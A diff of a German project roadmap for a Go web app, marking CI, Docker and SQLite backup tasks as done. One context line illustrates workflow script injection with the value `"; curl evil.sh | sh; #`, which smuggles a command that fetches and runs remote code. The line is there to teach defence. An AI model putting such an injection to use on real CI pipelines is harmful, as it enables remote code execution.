@@ -59,7 +59,7 @@ Zeiten gelten bei 1–2 h pro Tag. Wichtig ist die Reihenfolge, nicht das Datum.
 
 **Was schon da ist:** Branch-Schutz, Conventions-Check (Branch/PR-Titel), signierte Commits,
 `.gitattributes`/`.editorconfig`, CI mit Build, `go vet`, `go test -race`, golangci-lint,
-Multi-Stage-`Dockerfile`, `docker-compose.yml` mit Caddy, `scripts/backup.sh` (fehlerhaft, siehe 2.6).
+Multi-Stage-`Dockerfile`, `docker-compose.yml` mit Caddy, `scripts/backup.sh`, `.dockerignore`.
 
 ---
 
@@ -167,7 +167,7 @@ grün, in der CI rot (oder umgekehrt). Ein gemeinsamer Einstiegspunkt verhindert
   aus. Such nach „self-documenting Makefile“.
 - `.PHONY` kann alle nicht-dateibasierten Ziele gesammelt an einer Stelle nennen. Eine
   eigene `.PHONY`-Zeile pro Ziel ist ebenfalls gültig, aber nicht erforderlich. Ein Ziel,
-  das eine echte Datei erzeugt (hier `tailwindcss`), gehört nicht in `.PHONY`.
+  das eine echte Datei erzeugt (zum Beispiel ein gebautes Binary), gehört nicht in `.PHONY`.
 
 **Fertig, wenn:** Du baust absichtlich einen Formatierungsfehler ein (Leerzeichen statt Tab),
 `make ci` schlägt lokal fehl und die CI im PR ebenfalls, mit verständlicher Meldung.
@@ -246,8 +246,8 @@ wie `"; curl evil.sh | sh; #` würde ausgeführt (Script Injection).
 - Im PR wird gebaut, aber **nicht** gepusht. Gepusht wird nur von `main` (Phase 2).
 
 **Aufgaben**
-- [ ] `.dockerignore` anlegen (fehlt bisher). Überleg, was nicht in den Build-Kontext gehört:
-      `.git`, lokale DB, `.env`, `tailwindcss`-Binary, `bin/`, IDE-Ordner.
+- [x] `.dockerignore` anlegen (mit v1 Beta erledigt). Überleg, was nicht in den Build-Kontext gehört:
+      `.git`, lokale DB, `.env`, `bin/`, IDE-Ordner.
 - [ ] Job „image“: baut mit Buildx, ohne Push, lädt das Image lokal in den Runner, scannt es
       mit Trivy.
 - [ ] Zusätzlich `trivy config` auf `Dockerfile` und `docker-compose.yml`.
@@ -453,7 +453,8 @@ wirklich ausgeführt.
 **Hintergrund**
 - Die App nutzt SQLite im **WAL-Modus**: Änderungen landen erst in `studigame.db-wal` und
   werden später in die Hauptdatei geschrieben. Ein einfaches `cp` der `.db`-Datei im laufenden
-  Betrieb kann eine inkonsistente Kopie erzeugen. Genau das macht `scripts/backup.sh` heute.
+  Betrieb kann eine inkonsistente Kopie erzeugen. Genau das machte `scripts/backup.sh` bis zur
+  v1 Beta; heute ruft es `server backup` auf (`VACUUM INTO`).
 - Konsistente Wege: der SQLite-Befehl `.backup` oder `VACUUM INTO 'datei'`.
 - **RPO** (Recovery Point Objective): wie viele Daten darfst du maximal verlieren (z. B. 24 h).
   **RTO** (Recovery Time Objective): wie lange darf die Wiederherstellung dauern (z. B. 30 min).
@@ -462,7 +463,7 @@ wirklich ausgeführt.
 - Ein Backup gilt erst als Backup, wenn ein Restore getestet ist.
 
 **Aufgaben**
-- [ ] `scripts/backup.sh` auf eine konsistente Methode umbauen.
+- [x] `scripts/backup.sh` auf eine konsistente Methode umbauen (mit v1 Beta erledigt).
 - [ ] Backup außer Haus kopieren (Hetzner Storage Box oder Object Storage) 🙋.
 - [ ] Nächtlich per `systemd`-Timer oder Cron.
 - [ ] Restore auf einem frischen Container testen, Zeit stoppen.
